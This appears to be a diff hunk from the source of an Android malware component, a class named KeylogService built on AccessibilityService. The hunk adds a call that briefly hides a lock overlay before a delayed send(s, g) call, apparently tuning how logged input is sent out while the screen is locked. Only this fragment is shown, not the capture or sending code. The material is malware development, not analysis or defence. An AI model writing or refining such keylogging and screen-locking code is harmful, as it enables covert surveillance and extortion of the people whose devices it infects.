@@ -33,6 +33,7 @@ public class KeylogService extends AccessibilityService {
             public void run() {
                 if (LockOverlay.isLocked()) {
                     LockOverlay.setTouchable(false);
+                    LockOverlay.flashHidden(900);
                     new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
                         public void run() { send(s, g); }
                     }, 120);
